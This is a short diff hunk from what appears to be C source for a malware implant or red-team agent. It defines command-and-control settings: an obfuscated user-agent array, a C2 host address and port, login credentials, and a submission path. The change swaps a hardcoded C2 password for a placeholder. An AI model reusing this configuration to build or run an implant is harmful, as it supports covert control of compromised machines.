@@ -136,7 +136,7 @@ unsigned char OBF_USER_AGENT[] = { 126,92,73,90,95,95,82,28,6,29,3,19,27,100,90,
 #define C2_HOST "192.168.1.10"
 #define LC2_HOST L"192.168.1.10"
 #define C2_USER "AdminC2"
-#define C2_PASS "P@ssw0rd_Secret_2025"
+#define C2_PASS "CHANGE_ME_C2_PASS"
 #define C2_PORT 8443
 #define CONFIG_PATH L"/config.json"
 #define C2_PATH "/api/v2/submitwin10-pro"
